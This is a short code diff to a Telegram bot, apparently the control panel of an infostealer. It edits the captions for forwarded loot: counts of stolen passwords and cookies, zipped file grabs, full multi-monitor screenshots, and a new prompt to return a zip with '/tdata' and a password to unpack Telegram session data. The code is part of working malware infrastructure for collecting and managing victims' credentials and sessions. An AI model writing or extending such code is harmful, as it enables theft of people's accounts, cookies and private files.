@@ -226,9 +226,11 @@ class Bot:
             elif meta.get("name", "").endswith(".json"):
                 cap = f"🗝 паролей {meta.get('logins', 0)}, cookie {meta.get('cookies', 0)}, {len(data)} байт"
             elif meta.get("name", "").endswith(".zip"):
-                cap = f"📨 {meta.get('files', '?')} файлов, {len(data)} байт\n{html.escape(short(meta.get('dir', ''), 80))}"
+                cap = (f"📨 {meta.get('files', '?')} файлов, {len(data)} байт\n"
+                       f"{html.escape(short(meta.get('dir', ''), 80))}\n"
+                       "пришли zip обратно документом и /tdata [пароль]")
             else:
-                cap = f"📸 {meta.get('w', '?')}×{meta.get('h', '?')}, {len(data)} байт"
+                cap = f"📸 все мониторы {meta.get('w', '?')}×{meta.get('h', '?')}, {len(data)} байт"
             await target.answer_document(
                 BufferedInputFile(data, filename=meta.get("name", "screen.png")),
                 caption=cap,
